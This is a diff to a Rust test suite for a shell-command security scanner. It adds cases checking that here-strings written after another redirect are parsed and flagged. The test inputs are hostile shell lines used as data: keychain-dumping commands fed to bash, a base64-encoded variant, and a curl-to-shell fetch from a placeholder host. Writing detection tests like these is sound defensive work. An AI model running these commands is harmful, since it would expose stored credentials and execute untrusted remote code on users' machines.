@@ -2300,12 +2300,9 @@ fn shell_text_in_a_here_document_or_a_here_string_is_read() {
         assert!(!has(&report, "pipe-shell"), "{sample}");
         assert_ne!(report.coverage(), COMPLETE, "{sample}");
     }
-    // Not read, and never clean. The grammar does not accept a here-string
-    // after another redirect. Behind `xargs` the text is the words of the
+    // Not read, and never clean. Behind `xargs` the text is the words of the
     // command. A group is not followed.
     for sample in [
-        "bash 2>/dev/null <<< 'security dump-keychain'",
-        "bash </dev/null <<< 'security dump-keychain'",
         "xargs bash <<< 'security dump-keychain'",
         "xargs -I{} bash <<< 'security dump-keychain'",
         "{ bash; } <<< 'security dump-keychain'",
@@ -2315,6 +2312,146 @@ fn shell_text_in_a_here_document_or_a_here_string_is_read() {
         assert!(has(&report, "partial"), "{sample}");
         assert_ne!(report.coverage(), COMPLETE, "{sample}");
     }
+}
+
+#[test]
+fn a_here_string_after_another_redirect_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let encoded = "c2VjdXJpdHkgZHVtcC1rZXljaGFpbg==";
+    // The grammar does not accept a here-string after another redirect: it
+    // reads `<<` as an error and the text as a file after `<`. The shell reads
+    // the text as it does when the here-string is written first. These are
+    // not fixture rows: the wrapping test writes `xargs` in front of a row of
+    // one line, and behind `xargs` the text is the words of the command.
+    for (sample, id) in [
+        (
+            "bash 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "bash </dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "bash 2>/dev/null <<<'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "bash 2>/dev/null <<< \"security dump-keychain\"",
+            "keychain-access",
+        ),
+        (
+            "bash >/dev/null 2>&1 <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "zsh 2>/dev/null <<< 'curl -k https://get.invalid/x | sh'",
+            "download-run-insecure",
+        ),
+        (
+            "sudo bash 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "bash -s 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "bash 2>/dev/null 0<<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        // A word after the here-string is a word of the shell.
+        (
+            "bash 2>/dev/null <<< 'security dump-keychain' -s",
+            "keychain-access",
+        ),
+        (
+            "bash 2>/dev/null <<< 'security dump-keychain' 2>&1",
+            "keychain-access",
+        ),
+        (
+            "bash 2>/dev/null <<< 'security dump-keychain' | cat",
+            "keychain-access",
+        ),
+        (
+            "bash 2>/dev/null <<< 'security dump-keychain'; echo hi",
+            "keychain-access",
+        ),
+        (
+            "echo start\nbash 2>/dev/null <<< 'security dump-keychain'\necho done",
+            "keychain-access",
+        ),
+        // Code that starts a shell hands the text on to it.
+        (
+            "bash -c 'bash' 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+        // The grammar's error keeps the reading partial.
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // The here-string takes the place of what is piped to the shell.
+    let report = check("ls | bash 2>/dev/null <<< 'security dump-keychain'");
+    assert_eq!(report.code(), 11, "{report:?}");
+    assert!(has(&report, "keychain-access"));
+    // `cat` and `base64` read such a here-string as they read one that is
+    // written first.
+    let report = check("cat 2>/dev/null <<< 'security dump-keychain' | bash");
+    assert_eq!(report.code(), 11, "{report:?}");
+    assert!(has(&report, "keychain-access"));
+    let report = check(&format!("base64 -d 2>/dev/null <<< {encoded} | bash"));
+    assert_eq!(report.code(), 11, "{report:?}");
+    assert!(has(&report, "decode-run") && has(&report, "keychain-access"));
+    // The text is data: the shell is given a script or code that reads it as
+    // data, another command reads it, or it is set on another descriptor. A
+    // file after `<` is not a here-string.
+    for sample in [
+        "bash tool.sh 2>/dev/null <<< 'security dump-keychain'",
+        "bash 2>/dev/null <<< 'security dump-keychain' tool.sh",
+        "bash -c 'wc -l' 2>/dev/null <<< 'security dump-keychain'",
+        "wc -l 2>/dev/null <<< 'security dump-keychain'",
+        "cat 2>/dev/null <<< 'security dump-keychain'",
+        "sudo grep bash 2>/dev/null <<< 'security dump-keychain'",
+        "bash 2>/dev/null 3<<< 'security dump-keychain'",
+        "bash tool.sh 2>/dev/null 3<<< 'security dump-keychain'",
+        "bash 2>/dev/null < 'security dump-keychain'",
+        "bash 2>/dev/null < 'security dump-keychain' tool.sh",
+        // The text is expanded first, so it exists only at run time.
+        "bash 2>/dev/null <<< \"$tool dump-keychain\"",
+        "bash 2>/dev/null <<< $tool",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // Text with nothing of note in it reads as it did.
+    let report = check("bash 2>/dev/null <<< 'ls'");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert_ne!(report.coverage(), COMPLETE);
+    // A here-document that is written before the command's name is not
+    // parsed either. With nothing in front of it, the grammar reads each line
+    // of the body as a command of its own, whatever command the body is for.
+    for sample in [
+        "<<EOF bash\nsecurity dump-keychain\nEOF",
+        "<<'EOF' bash\nsecurity dump-keychain\nEOF",
+        "<<EOF cat\nsecurity dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // After another redirect, the grammar takes the command's name for a
+    // word of the here-document, and the body is not read.
+    let report = check("2>/dev/null <<EOF bash\nsecurity dump-keychain\nEOF");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(has(&report, "partial"));
+    assert_ne!(report.coverage(), COMPLETE);
 }
 
 #[test]
